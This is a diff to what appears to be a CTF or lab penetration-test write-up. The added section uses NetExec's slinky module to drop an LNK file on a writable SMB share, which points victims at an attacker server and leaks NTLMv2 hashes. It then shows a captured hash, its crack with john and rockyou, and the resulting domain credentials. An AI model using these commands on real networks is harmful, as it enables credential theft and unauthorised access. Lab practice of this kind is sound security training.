@@ -122,10 +122,51 @@ smb: \>
 
 ```
 
-#### Since it's writable, I am trying to NTML_Theft.py it
+#### Since it's writable, I am trying to NTML_Theft.py it. I've tried it for a while, but it's doesn't work for me this time. So I try Slinky module. it works.
+
+```
+nxc smb $IP -u 'guest' -p '' -M slinky -o SERVER=192.168.211.2 NAME=0xB1rd SHARES=Uploads
+/usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
+  return True
+SMB         10.0.0.6        445    WS-IT            [*] Windows 11 / Server 2025 Build 26100 x64 (name:WS-IT) (domain:orion.local) (signing:True) (SMBv1:None)                                                                                                                                                          
+SMB         10.0.0.6        445    WS-IT            [+] orion.local\guest: 
+SMB         10.0.0.6        445    WS-IT            [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+SMB         10.0.0.6        445    WS-IT            [*] Enumerated shares
+SMB         10.0.0.6        445    WS-IT            Share           Permissions     Remark
+SMB         10.0.0.6        445    WS-IT            -----           -----------     ------
+SMB         10.0.0.6        445    WS-IT            ADMIN$                          Remote Admin
+SMB         10.0.0.6        445    WS-IT            C$                              Default share
+SMB         10.0.0.6        445    WS-IT            Company                         Company documents - all staff
+SMB         10.0.0.6        445    WS-IT            IPC$            READ            Remote IPC
+SMB         10.0.0.6        445    WS-IT            IT                              IT admins only
+SMB         10.0.0.6        445    WS-IT            Uploads         READ,WRITE      Public Upload Share
+SLINKY      10.0.0.6        445    WS-IT            [+] Found writable share: Uploads
+SLINKY      10.0.0.6        445    WS-IT            [+] Created LNK file on the Uploads share
+
+```
+
+```
+ORION\b.williams
+[SMB] NTLMv2-SSP Hash     : b.williams::ORION:18a819eb63a1105e:18CAE012F9721C94CDFBDD1663247F32:010100000000000000B269566198DD018D748A5567381A960000000002000800520053004800480001001E00570049004E002D004E00350054003300480044005200320051004700460004003400570049004E002D004E0035005400330048004400520032005100470046002E0052005300480048002E004C004F00430041004C000300140052005300480048002E004C004F00430041004C000500140052005300480048002E004C004F00430041004C000700080000B269566198DD01060004000200000008003000300000000000000000000000002000001C331DA9556B5BBCB2D47AC602BD60EC9EDE25D564F34CEAA55D30DA449EC08D0A001000000000000000000000000000000000000900240063006900660073002F003100390032002E003100360038002E003200310031002E0032000000000000000000 
 
 
+john hash_ntlm --wordlist=/usr/share/wordlists/rockyou.txt
+Using default input encoding: UTF-8
+Loaded 1 password hash (netntlmv2, NTLMv2 C/R [MD4 HMAC-MD5 32/64])
+Will run 5 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+williams123      (b.williams)     
+1g 0:00:00:00 DONE (2026-12-30 13:29) 11.11g/s 3640Kp/s 3640Kc/s 3640KC/s 24782478..01diva
+Use the "--show --format=netntlmv2" options to display all of the cracked passwords reliably
+Session completed. 
 
+```
+
+
+DOMAIN=orion.local
+IP=10.0.0.5
+USER=b.williams
+PASS=williams123
 ## Initial Access 
 
 ## Post Exploitation 
